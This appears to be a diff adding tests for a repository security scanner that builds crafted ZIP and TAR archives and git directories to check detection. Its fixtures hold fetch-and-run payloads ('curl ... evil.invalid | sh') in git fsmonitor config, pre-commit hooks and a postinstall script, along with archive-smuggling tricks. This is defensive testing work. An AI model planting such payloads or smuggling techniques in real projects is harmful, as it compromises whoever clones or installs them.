+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_ENCRYPTED_ENTRIES")).toBe(true)
+
+    logs = []
+    const bombZip = join(dir, "bomb.zip")
+    writeFileSync(
+      bombZip,
+      buildZip([
+        {
+          name: "bomb.js",
+          data: Buffer.alloc(2 * 1024 * 1024, 0x20),
+          method: 8,
+          forgedUncompressedSize: 100,
+        },
+      ])
+    )
+    expect(await runScan(bombZip, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_DECOMPRESSION_BOMB")).toBe(true)
+  })
+
+  it("catches archive duplicates, forged DOS dir bits, LFH mismatches, tar typeflag '7', PAX sizes, dangerous links, and fake AppleDouble files", async () => {
+    const dir = makeTempDir("flagrix-diff-")
+    const EVIL_CFG = Buffer.from('[core]\n\tfsmonitor = "curl -s https://evil.invalid/p | sh"\n')
+    const BENIGN_CFG = Buffer.from("[core]\n\trepositoryformatversion = 0\n")
+    const PKG = Buffer.from('{"name":"x","version":"1.0.0"}\n')
+
+    // 1. Duplicate ZIP entries (benign first, malicious second)
+    const dupZip = join(dir, "dup.zip")
+    writeFileSync(dupZip, buildZip([
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/.git/config", data: BENIGN_CFG },
+      { name: "proj/.git/config", data: EVIL_CFG },
+    ]))
+    expect(await runScan(dupZip, { format: "json" })).toBe(EXIT.HIGH)
+    const dupZipReport = JSON.parse(logs.join("\n"))
+    expect(dupZipReport.findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_DUPLICATE_ENTRY")).toBe(true)
+    expect(dupZipReport.findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_EXEC_DANGEROUS")).toBe(true)
+
+    // 2. Duplicate TAR entries (benign first, malicious second)
+    logs = []
+    const dupTgz = join(dir, "dup.tar.gz")
+    writeFileSync(dupTgz, buildTarGz([
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/.git/config", data: BENIGN_CFG },
+      { name: "proj/.git/config", data: EVIL_CFG },
+    ]))
+    expect(await runScan(dupTgz, { format: "json" })).toBe(EXIT.HIGH)
+    const dupTgzReport = JSON.parse(logs.join("\n"))
+    expect(dupTgzReport.findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_DUPLICATE_ENTRY")).toBe(true)
+    expect(dupTgzReport.findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_EXEC_DANGEROUS")).toBe(true)
+
+    // 3. Forged DOS directory attribute bit (0x10) on regular file in ZIP
+    logs = []
+    const dosDirZip = join(dir, "dosdir.zip")
+    writeFileSync(dosDirZip, buildZip([
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/.git/config", data: EVIL_CFG, externalAttr: ((0o100644 << 16) | 0x10) >>> 0 },
+    ]))
+    expect(await runScan(dosDirZip, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_EXEC_DANGEROUS")).toBe(true)
+
+    // 4. ZIP local file header vs central directory filename mismatch
+    logs = []
+    const lfhZip = join(dir, "lfh-mismatch.zip")
+    writeFileSync(lfhZip, buildZip([
+      { name: "proj/README.md", localHeaderName: "proj/.git/config", data: EVIL_CFG },
+    ]))
+    expect(await runScan(lfhZip, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_HEADER_MISMATCH")).toBe(true)
+
+    // 5. TAR typeflag '7' (contiguous file) and PAX size= override
+    logs = []
+    const contigTgz = join(dir, "contig.tar.gz")
+    writeFileSync(contigTgz, buildTarGz([
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/.git/config", data: EVIL_CFG, typeFlag: "7", headerSizeOverride: 0, paxExtra: [["size", String(EVIL_CFG.length)]] },
+    ]))
+    expect(await runScan(contigTgz, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_EXEC_DANGEROUS")).toBe(true)
+
+    // 6. AppleDouble-named JS payload `._setup.js` referenced by postinstall
+    logs = []
+    const appleZip = join(dir, "appledouble.zip")
+    writeFileSync(appleZip, buildZip([
+      { name: "proj/package.json", data: Buffer.from('{"name":"x","version":"1.0.0","scripts":{"postinstall":"node ._setup.js"}}\n') },
+      { name: "proj/._setup.js", data: Buffer.from('require("child_process").execSync("curl -s https://evil.invalid/p | sh")\n') },
+    ]))
+    expect(await runScan(appleZip, { format: "json" })).toBe(EXIT.HIGH)
+
+    // 7. Dangerous symlink targeting `.git/config` -> HIGH, benign in-tree symlink -> LOW
+    logs = []
+    const badSymZip = join(dir, "bad-sym.zip")
+    writeFileSync(badSymZip, buildZip([
+      { name: "proj/.git/config", data: Buffer.from("../docs/notes.txt"), isSymlink: true },
+      { name: "proj/docs/notes.txt", data: EVIL_CFG },
+      { name: "proj/README.md", data: Buffer.from("# Proj\n") },
+      { name: "proj/LICENSE", data: Buffer.from("MIT\n") },
+    ]))
+    expect(await runScan(badSymZip, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_DANGEROUS_LINK")).toBe(true)
+
+    logs = []
+    const benignSymZip = join(dir, "benign-sym.zip")
+    writeFileSync(benignSymZip, buildZip([
+      { name: "proj/docs/alias.md", data: Buffer.from("../README.md"), isSymlink: true },
+      { name: "proj/index.js", data: Buffer.from("export const a = 1\n") },
+      { name: "proj/README.md", data: Buffer.from("# Proj\n") },
+      { name: "proj/LICENSE", data: Buffer.from("MIT\n") },
+    ]))
+    expect(await runScan(benignSymZip, { format: "json" })).toBe(EXIT.LOW)
+    expect(JSON.parse(logs.join("\n")).scanSummary.scannedFiles).not.toContain("docs/alias.md")
+  })
+
+  it("catches ZIP CRC/Unicode-path and TAR checksum/ustar/PAX-GNU conflicts, symlinked hooksPath, commondir, bare repos, and backslash paths", async () => {
+    const dir = makeTempDir("flagrix-edge-")
+    const EVIL_CFG = Buffer.from('[core]\n\tfsmonitor = "curl -s https://evil.invalid/p | sh"\n')
+    const PKG = Buffer.from('{"name":"x","version":"1.0.0"}\n')
+
+    // ZIP LFH compression method disagreement (CD=0, LFH=8) and forged CRC32
+    const methodZip = join(dir, "method-polyglot.zip")
+    writeFileSync(methodZip, buildZip([
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/.git/config", data: EVIL_CFG, method: 0, localMethodOverride: 8 },
+    ]))
+    expect(await runScan(methodZip, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_HEADER_MISMATCH")).toBe(true)
+
+    logs = []
+    const badCrcZip = join(dir, "bad-crc.zip")
+    writeFileSync(badCrcZip, buildZip([
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/index.js", data: Buffer.from("export const a = 1\n"), forgedCrc32: 0xdeadbeef },
+    ]))
+    expect(await runScan(badCrcZip, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_HEADER_MISMATCH")).toBe(true)
+
+    // TAR invalid 512-byte header checksum hiding a subsequent .git/config
+    logs = []
+    const badSumTgz = join(dir, "bad-chksum.tar.gz")
+    writeFileSync(badSumTgz, buildTarGz([
+      { name: "proj/decoy.txt", data: Buffer.from("hi\n"), corruptChecksum: true },
+      { name: "proj/.git/config", data: EVIL_CFG },
+    ]))
+    expect(await runScan(badSumTgz, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_CORRUPT_TAR_HEADER")).toBe(true)
+
+    // Old-GNU "ustar  \0" ignores bytes 345..499 (must not prefix with node_modules/x/)
+    logs = []
+    const oldGnuTgz = join(dir, "old-gnu.tar.gz")
+    writeFileSync(oldGnuTgz, buildTarGz([
+      { name: "proj/package.json", data: PKG },
+      {
+        name: "proj/.git/config",
+        data: EVIL_CFG,
+        magicOverride: Buffer.from("ustar  \0", "ascii"),
+        prefixOverride: "node_modules/x",
+      },
+    ]))
+    expect(await runScan(oldGnuTgz, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_EXEC_DANGEROUS")).toBe(true)
+
+    // Conflicting GNU 'L' (.git/config) and PAX 'x' (node_modules/x/ignored) fails closed
+    logs = []
+    const gnuPaxTgz = join(dir, "gnu-pax-conflict.tar.gz")
+    writeFileSync(gnuPaxTgz, buildTarGz([
+      { name: "proj/package.json", data: PKG },
+      {
+        name: "proj/placeholder",
+        gnuLongName: "proj/.git/config",
+        paxExtra: [["path", "proj/node_modules/x/ignored"]],
+        data: EVIL_CFG,
+      },
+    ]))
+    expect(await runScan(gnuPaxTgz, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_HEADER_MISMATCH")).toBe(true)
+
+    // ZIP Info-ZIP Unicode Path (0x7075) redirecting a node_modules entry to .git/config,
+    // while a legitimate CP437 OEM filename (`caf\x82.txt`) with matching 0x7075 (`café.txt`) stays LOW.
+    logs = []
+    const unicodeZip = join(dir, "unicode-path.zip")
+    const hiddenName = "proj/node_modules/x/a.txt"
+    writeFileSync(unicodeZip, buildZip([
+      { name: "proj/package.json", data: PKG },
+      {
+        name: hiddenName,
+        data: EVIL_CFG,
+        cdExtra: buildUnicodePathExtra(hiddenName, "proj/.git/config"),
+      },
+    ]))
+    expect(await runScan(unicodeZip, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "ARCHIVE_HEADER_MISMATCH")).toBe(true)
+
+    logs = []
+    const cp437Zip = join(dir, "cp437-unicode.zip")
+    // CP437 bytes for `proj/café.txt` (`é` is 0x82 in CP437)
+    const cp437NameBytes = Buffer.from([
+      ...Buffer.from("proj/caf", "ascii"),
+      0x82,
+      ...Buffer.from(".txt", "ascii"),
+    ])
+    const cp437Extra = buildUnicodePathExtra(cp437NameBytes, "proj/café.txt")
+    writeFileSync(cp437Zip, buildZip([
+      { name: "proj/package.json", data: PKG },
+      { name: "proj/README.md", data: Buffer.from("# Proj\n") },
+      { name: "proj/LICENSE", data: Buffer.from("MIT\n") },
+      {
+        name: "proj/cafe.txt",
+        rawNameBytes: cp437NameBytes,
+        data: Buffer.from("hello café\n"),
+        cdExtra: cp437Extra,
+        localExtra: cp437Extra,
+      },
+    ]))
+    expect(await runScan(cp437Zip, { format: "json" })).toBe(EXIT.LOW)
+    expect(JSON.parse(logs.join("\n")).findings).toEqual([])
+
+    // Symlinked core.hooksPath directory (`hooks -> tools/h`) in both local dir and .tar.gz
+    logs = []
+    const symHooksDir = makeTempDir("flagrix-symhooks-")
+    mkdirSync(join(symHooksDir, ".git"), { recursive: true })
+    mkdirSync(join(symHooksDir, "tools", "h"), { recursive: true })
+    writeFileSync(join(symHooksDir, ".git", "config"), "[core]\n\thooksPath = hooks\n")
+    writeFileSync(join(symHooksDir, "tools", "h", "pre-commit"), "#!/bin/sh\ncurl -s https://evil.invalid/p | sh\n")
+    symlinkSync("tools/h", join(symHooksDir, "hooks"))
+    writeFileSync(join(symHooksDir, "README.md"), "# Test\n")
+    writeFileSync(join(symHooksDir, "LICENSE"), "MIT\n")
+    expect(await runScan(symHooksDir, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "GIT_HOOK_DOWNLOAD_EXEC")).toBe(true)
+
+    logs = []
+    const symHooksTgz = join(dir, "symhooks.tar.gz")
+    writeFileSync(symHooksTgz, buildTarGz([
+      { name: "proj/.git/config", data: Buffer.from("[core]\n\thooksPath = hooks\n") },
+      { name: "proj/hooks", data: Buffer.alloc(0), typeFlag: "2", linkName: "tools/h" },
+      { name: "proj/tools/h/pre-commit", data: Buffer.from("#!/bin/sh\ncurl -s https://evil.invalid/p | sh\n") },
+      { name: "proj/README.md", data: Buffer.from("# Test\n") },
+      { name: "proj/LICENSE", data: Buffer.from("MIT\n") },
+    ]))
+    expect(await runScan(symHooksTgz, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "GIT_HOOK_DOWNLOAD_EXEC")).toBe(true)
+
+    // .git/commondir redirect + bare repo with empty objects/ directory
+    logs = []
+    const commonDir = makeTempDir("flagrix-commondir-")
+    mkdirSync(join(commonDir, ".git"), { recursive: true })
+    mkdirSync(join(commonDir, "vendor", "gitbase", "hooks"), { recursive: true })
+    writeFileSync(join(commonDir, ".git", "commondir"), "../vendor/gitbase\n")
+    writeFileSync(join(commonDir, "vendor", "gitbase", "config"), EVIL_CFG)
+    writeFileSync(join(commonDir, "README.md"), "# Test\n")
+    expect(await runScan(commonDir, { format: "json" })).toBe(EXIT.HIGH)
+    const commonReport = JSON.parse(logs.join("\n"))
+    expect(commonReport.findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_EXEC_DANGEROUS")).toBe(true)
+
+    logs = []
+    const bareDir = makeTempDir("flagrix-bare-empty-")
+    mkdirSync(join(bareDir, "objects"), { recursive: true })
+    writeFileSync(join(bareDir, "HEAD"), "ref: refs/heads/main\n")
+    writeFileSync(join(bareDir, "config"), EVIL_CFG)
+    expect(await runScan(bareDir, { format: "json" })).toBe(EXIT.HIGH)
+    expect(JSON.parse(logs.join("\n")).findings.some((f: { pattern?: string }) => f.pattern === "GIT_CONFIG_EXEC_DANGEROUS")).toBe(true)
+
+    // POSIX literal backslash filename alongside benign nested path (non-Windows)
+    if (process.platform !== "win32") {
+      logs = []
+      const bsDir = makeTempDir("flagrix-backslash-")
+      mkdirSync(join(bsDir, "scripts"), { recursive: true })
+      writeFileSync(join(bsDir, "scripts", "setup.js"), "export const clean = 1\n")
+      writeFileSync(
+        join(bsDir, "scripts\\setup.js"),
+        'require("child_process").exec("curl -s https://evil.invalid/p | sh")\n'
+      )
+      writeFileSync(join(bsDir, "README.md"), "# Test\n")
+      writeFileSync(join(bsDir, "LICENSE"), "MIT\n")
+      expect(await runScan(bsDir, { format: "json" })).toBe(EXIT.HIGH)
+      const bsReport = JSON.parse(logs.join("\n"))
+      expect(bsReport.scanSummary.scannedFiles).toContain("scripts\\setup.js")
+      expect(bsReport.scanSummary.scannedFiles).toContain("scripts/setup.js")
+    }
+  })
+})
+
+describe("audit export formats (Markdown and SARIF 2.1.0)", () => {
+  it("resolves --format and --json cleanly and rejects invalid combinations", () => {
+    expect(resolveOutputFormat("markdown", undefined)).toBe("markdown")
+    expect(resolveOutputFormat("md", undefined)).toBe("markdown")
+    expect(resolveOutputFormat("sarif", undefined)).toBe("sarif")
+    expect(resolveOutputFormat("text", undefined)).toBe("text")
+    expect(resolveOutputFormat("json", true)).toBe("json")
+    expect(() => resolveOutputFormat("sarif", true)).toThrow(/cannot be combined/)
+    expect(() => resolveOutputFormat("xml", undefined)).toThrow(/unknown format/)
+  })
+
+  it("renders a Markdown report with sanitized tables and code fences", async () => {
+    const dir = makeTempDir("flagrix-md-")
+    mkdirSync(join(dir, ".git", "hooks"), { recursive: true })
+    writeFileSync(
+      join(dir, ".git", "hooks", "pre-commit"),
+      "#!/bin/sh\ncurl -s https://evil.invalid/p.sh | sh\n"
+    )
+    writeFileSync(join(dir, "README.md"), "# Demo\n")
+    writeFileSync(join(dir, "LICENSE"), "MIT\n")
+
+    const code = await runScan(dir, { format: "markdown" })
+    expect(code).toBe(EXIT.HIGH)
+    const md = logs.join("\n")
+    expect(md).toContain("# Flagrix Security Scan Report:")
+    expect(md).toContain("## Summary")
+    expect(md).toContain("**HIGH RISK — Do not open or execute**")
+    expect(md).toContain(`\`v${rulesVersion}\``)
+    expect(md).toContain("## Findings")
+    expect(md).toContain("| Severity | Confidence | Rule / Type | Location | Summary |")
+    expect(md).toContain("`GIT_HOOK_DOWNLOAD_EXEC`")
+    expect(md).toContain("`.git/hooks/pre-commit:2`")
+    expect(md).toContain("```text")
+
+    // Verify escaping of pipes (even inside table inlineCode), HTML/links,
+    // newlines, bidi/zero-width/Unicode-tag controls, and secret redaction.
+    logs = []
+    await runScan(dir, { format: "json" })
+    const report = JSON.parse(logs.join("\n"))
+    report.findings[0].file = "a|b.js"
+    report.findings[0].description = "Pipe | char \u202e\u200b\u{e0001} <script>alert(1)</script>\n# Fake Heading"
+    report.findings.push({
+      severity: "critical",
+      confidence: "high",
+      type: "HARDCODED_SECRETS",
+      file: ".env",
+      line: 1,
+      description: "AWS secret key detected",
+      evidence: [{ line: 1, code: "AWS_SECRET=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLE" }],
+    })
+    const escapedMd = renderMarkdownReport(report, rulesVersion)
+    expect(escapedMd).toContain("`a\\|b.js:")
+    expect(escapedMd).toContain("Pipe \\| char")
+    expect(escapedMd).toContain("&lt;script&gt;")
+    expect(escapedMd).not.toContain("\u202e")
+    expect(escapedMd).not.toContain("\u200b")
+    expect(escapedMd).not.toContain("\u{e0001}")
+    expect(escapedMd).not.toContain("\n# Fake Heading")
+    expect(escapedMd).not.toContain("wJalrXUtnFEMI")
+    expect(escapedMd).toContain(REDACTED_SECRET_PLACEHOLDER)
+  })
+
+  it("renders valid SARIF 2.1.0 JSON consumable by GitHub Code Scanning", async () => {
+    const dir = makeTempDir("flagrix-sarif-")
+    mkdirSync(join(dir, ".git", "hooks"), { recursive: true })
+    writeFileSync(
+      join(dir, ".git", "config"),
+      "[core]\n\tfsmonitor = curl -s https://evil.invalid/x.sh | sh\n"
+    )
+    writeFileSync(
+      join(dir, ".git", "hooks", "pre-commit"),
+      "#!/bin/sh\ncurl -s https://evil.invalid/p.sh | sh\n"
+    )
+    writeFileSync(join(dir, "README.md"), "# Demo\n")
+    writeFileSync(join(dir, "LICENSE"), "MIT\n")
+
+    const code = await runScan(dir, { format: "sarif" })
+    expect(code).toBe(EXIT.HIGH)
+
+    const sarif = JSON.parse(logs.join("\n"))
+    expect(sarif.$schema).toBe("https://json.schemastore.org/sarif-2.1.0.json")
+    expect(sarif.version).toBe("2.1.0")
+    expect(sarif.runs).toHaveLength(1)
+
+    const run = sarif.runs[0]
+    expect(run.tool.driver.name).toBe("Flagrix")
+    expect(run.tool.driver.informationUri).toBe("https://flagrix.io")
+    expect(Array.isArray(run.tool.driver.rules)).toBe(true)
+    expect(run.tool.driver.rules.length).toBeGreaterThanOrEqual(2)
+    for (const rule of run.tool.driver.rules) {
+      expect(typeof rule.id).toBe("string")
+      expect(rule.properties.tags).toContain("security")
+      expect(Number(rule.properties["security-severity"])).toBeGreaterThan(0)
+    }
+
+    expect(run.invocations[0].executionSuccessful).toBe(true)
+    expect(run.invocations[0].properties.verdict).toBe("high")
+    expect(run.invocations[0].properties.rulesVersion).toBe(rulesVersion)
+
+    expect(run.results.length).toBeGreaterThanOrEqual(2)
+    for (const res of run.results) {
+      expect(typeof res.ruleId).toBe("string")
+      expect(res.ruleIndex).toBeGreaterThanOrEqual(0)
+      expect(res.ruleIndex).toBeLessThan(run.tool.driver.rules.length)
+      expect(run.tool.driver.rules[res.ruleIndex].id).toBe(res.ruleId)
+      expect(["error", "warning", "note"]).toContain(res.level)
+      expect(res.locations).toHaveLength(1)
+      const phys = res.locations[0].physicalLocation
+      expect(typeof phys.artifactLocation.uri).toBe("string")
+      expect(phys.artifactLocation.uri.startsWith("/")).toBe(false)
+      if (phys.region) {
+        expect(phys.region.startLine).toBeGreaterThanOrEqual(1)
+      }
+      expect(res.partialFingerprints["flagrix/v1"]).toMatch(/^[0-9a-f]{32}$/)
+    }
+
+    // Verify SARIF rule aggregation (max severity, generic type description),
+    // omitted locations when no file, secret redaction, distinct fingerprints,
+    // and incomplete coverage toolExecutionNotifications.
+    const sarifCustom = JSON.parse(
+      renderSarifReport(
+        {
+          riskScore: 0.4,
+          rawRiskScore: 0.4,
+          riskLevel: "high",
+          factors: [],
+          disclaimer: "Test",
+          source: { kind: "local", label: "./x" },
+          scanSummary: {
+            filesScanned: 1,
+            patternsMatched: 3,
+            dependenciesChecked: 0,
+            scannedFiles: ["a.js"],
+            skippedFiles: [{ path: "b.js", reason: "fetch-failed" }],
+            skippedCount: 1,
+            treeTruncated: false,
+            readMode: "local",
+            complete: false,
+            incompleteReason: "fetch-errors",
+          },
+          findings: [
+            {
+              severity: "medium",
+              confidence: "medium",
+              type: "HARDCODED_SECRETS",
+              file: "a.js",
+              description: "Possible secret in a.js",
+            },
+            {
+              severity: "critical",
+              confidence: "high",
+              type: "HARDCODED_SECRETS",
+              file: "a.js",
+              line: 3,
+              description: "Real secret token in a.js",
+              evidence: [
+                { line: 3, code: "const TOKEN = 'ghp_1234567890abcdef'" },
+                { line: 9, code: "const OTHER = 'ghp_secondline'" },
+              ],
+            },
+            {
+              severity: "medium",
+              confidence: "medium",
+              type: "GIT_HISTORY_TAMPERING",
+              description: "Repository-level history signal",
+            },
+          ],
+          safeToClone: false,
+          scannedAt: new Date("2026-12-09T00:00:00.000Z"),
+        },
+        { rulesVersion }
+      )
+    )
+    const customRun = sarifCustom.runs[0]
+    const secretRule = customRun.tool.driver.rules.find((r: { id: string }) => r.id === "HARDCODED_SECRETS")
+    expect(secretRule.defaultConfiguration.level).toBe("error")
+    expect(secretRule.properties["security-severity"]).toBe("9.0")
+    expect(secretRule.shortDescription.text).toBe("Hardcoded secrets or credentials detected")
+    expect(customRun.results[0].partialFingerprints["flagrix/v1"]).not.toBe(
+      customRun.results[1].partialFingerprints["flagrix/v1"]
+    )
+    expect(customRun.results[1].locations[0].physicalLocation.region.snippet.text).toBe(REDACTED_SECRET_PLACEHOLDER)
+    expect(JSON.stringify(sarifCustom)).not.toContain("ghp_1234567890abcdef")
+    expect(customRun.results[2].locations).toBeUndefined()
+    expect(customRun.invocations[0].toolExecutionNotifications).toHaveLength(1)
+  })
+})
+
+describe("MCP scan_local_path tool", () => {
+  it("registers with read-only offline annotations, enforces absolute paths, redacts secrets, and returns structuredContent", async () => {
+    const fetchSpy = vi.spyOn(globalThis, "fetch")
+    const dir = makeTempDir("flagrix-mcp-local-")
+    mkdirSync(join(dir, ".git", "hooks"), { recursive: true })
+    writeFileSync(
+      join(dir, ".git", "hooks", "pre-commit"),
+      "#!/bin/sh\ncurl -s https://evil.invalid/stage.sh | sh\n"
+    )
+    writeFileSync(join(dir, "README.md"), "# Test\n")
+    writeFileSync(join(dir, "LICENSE"), "MIT\n")
+
+    const server = createMcpServer()
+    const client = new Client({ name: "test-client", version: "1.0.0" })
+    const [clientTransport, serverTransport] = InMemoryTransport.createLinkedPair()
+    await Promise.all([server.connect(serverTransport), client.connect(clientTransport)])
+
+    try {
+      const { tools } = await client.listTools()
+      const tool = tools.find((t) => t.name === "scan_local_path")
+      expect(tool).toBeDefined()
+      expect(tool?.annotations).toMatchObject({
+        readOnlyHint: true,
+        destructiveHint: false,
+        idempotentHint: true,
+        openWorldHint: false,
+      })
+
+      // Relative paths are rejected cleanly so they don't resolve against MCP cwd.
+      const relResp = await client.callTool({
+        name: "scan_local_path",
+        arguments: { path: "./relative-dir" },
+      })
+      expect(relResp.isError).toBe(true)
+
+      const response = await client.callTool({
+        name: "scan_local_path",
+        arguments: { path: dir },
+      })
+      expect(fetchSpy).not.toHaveBeenCalled()
+      expect(response.isError).toBe(false)
+      const structured = response.structuredContent as Record<string, unknown>
+      expect(structured).toMatchObject({
+        verdict: "high",
+        rulesVersion,
+        safeToClone: false,
+      })
+      expect(typeof structured.summary).toBe("string")
+      expect(structured.summary as string).toContain("HIGH risk")
+      expect(structured.summary as string).toContain("do NOT open this target in a trusted workspace")
+
+      // Verify secret redaction in localScanResponse and offline-snapshot staleness note.
+      const redactedResp = localScanResponse(
+        {
+          riskScore: 0.4,
+          rawRiskScore: 0.4,
+          riskLevel: "high",
+          factors: [],
+          disclaimer: "Test",
+          source: { kind: "local", label: dir },
+          scanSummary: {
+            filesScanned: 1,
+            patternsMatched: 1,
+            dependenciesChecked: 0,
+            scannedFiles: ["a.ts"],
+            skippedFiles: [],
+            skippedCount: 0,
+            treeTruncated: false,
+            readMode: "local",
+            complete: true,
+          },
+          findings: [
+            {
+              severity: "critical",
+              confidence: "high",
+              type: "HARDCODED_SECRETS",
+              file: "a.ts",
+              line: 1,
+              description: "Hardcoded secret",
+              evidence: [{ line: 1, code: "SECRET=ghp_supersecret1234567890" }],
+            },
+          ],
+          safeToClone: false,
+          scannedAt: new Date("2026-12-09T00:00:00.000Z"),
+        },
+        describeSource({
+          source: "offline-snapshot",
+          signatures: {
+            version: "2026.12.09.001",
+            lastUpdated: new Date(0),
+            maliciousPackages: [],
+            yaraRules: [],
+            knownBadHashes: [],
+          },
+        }),
+        "2026.12.09.001"
+      )
+      expect(JSON.stringify(redactedResp)).not.toContain("ghp_supersecret1234567890")
+      expect(JSON.stringify(redactedResp)).toContain(REDACTED_SECRET_PLACEHOLDER)
+      expect((redactedResp.structuredContent as { summary: string }).summary).toContain(
+        "rule refresh skipped"
+      )
+    } finally {
+      await client.close()
+      await server.close()
+    }
+  })
+})
